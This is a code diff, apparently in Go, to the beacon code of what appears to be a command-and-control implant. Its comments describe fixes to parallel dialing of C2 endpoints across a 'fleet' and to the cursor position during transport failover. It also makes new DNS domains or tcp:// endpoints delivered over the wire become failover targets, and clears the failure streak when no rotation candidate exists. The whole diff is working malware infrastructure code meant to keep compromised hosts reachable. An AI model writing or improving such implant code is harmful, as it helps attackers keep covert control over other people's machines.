@@ -93,6 +93,11 @@ func sendWithMode(body []byte) []byte {
 		return nil
 
 	case C2ModeParallel:
+		// All endpoints are dialed concurrently, so every attempt must finish
+		// before the stats are settled: returning on the first success left the
+		// remaining goroutines running, and their recordFailure/recordSuccess
+		// landed AFTER the winner's reset -- marking a working C2 as failed and
+		// tripping dead mode on a fleet that was answering.
 		type parResp struct {
 			data []byte
 			idx  int
@@ -105,20 +110,25 @@ func sendWithMode(body []byte) []byte {
 				ch <- parResp{data, idx}
 			}()
 		}
-		hasFailure := false
+		var winner parResp
+		found := false
 		for i := 0; i < len(urls); i++ {
 			r := <-ch
 			if r.data != nil {
 				recordSuccess(r.idx)
-				currentC2Idx.Store(int32(r.idx))
-				return r.data
+				if !found {
+					winner = r
+					found = true
+				}
+				continue
 			}
 			recordFailure(r.idx)
-			hasFailure = true
 		}
-		if hasFailure {
-			checkAllDead()
+		if found {
+			currentC2Idx.Store(int32(winner.idx))
+			return winner.data
 		}
+		checkAllDead()
 		return nil
 
 	default:
@@ -275,6 +285,18 @@ func getTransportCandidates() []string {
 	return transportCandidates
 }
 
+// refreshTransportCandidates rebuilds the cached candidate list. The cache was
+// built once from the transport configuration present at the time and never
+// invalidated, so a config-over-wire change (a DNS domain delivered later, a
+// new tcp:// endpoint) never became a failover target for the life of the
+// process. Callers that just changed the URL list or DNS settings use this.
+func refreshTransportCandidates() {
+	transportCandidatesMu.Lock()
+	transportCandidates = nil
+	transportCandidatesMu.Unlock()
+	_ = getTransportCandidates()
+}
+
 // applyTransport switches the active transport by setting the globals the
 // beacon dispatcher keys on. In secure-only mode a cleartext transport is
 // refused: downgrading after a TLS failure is the attack we are preventing.
@@ -300,6 +322,10 @@ func applyTransport(name string) {
 		name = "http"
 		setProtocolAndTransport("http", "http")
 	}
+	// Move the endpoint cursor with the transport. Leaving it on the previous
+	// (failing) entry made the next beacon retry the dead primary first: the
+	// transport had rotated but every attempt still started at the same index,
+	// so failover only helped when the old endpoint happened to come last.
 	if idx, ok := indexOfTransportURL(name); ok {
 		currentC2Idx.Store(int32(idx))
 	}
@@ -394,6 +420,14 @@ func maybeRotateTransport() {
 			next = candidate
 			break
 		}
+	}
+	// Rotation was requested but no usable candidate exists (a single-entry
+	// list, or everything else blocked by secure-only). Clear the streak so the
+	// next failure starts a fresh window instead of re-running the whole sweep
+	// on every beacon.
+	if next == cur {
+		atomic.StoreInt32(&transportFailStreak, 0)
+		return
 	}
 	atomic.StoreInt32(&currentTransportIdx, int32(idx))
 	applyTransport(next)
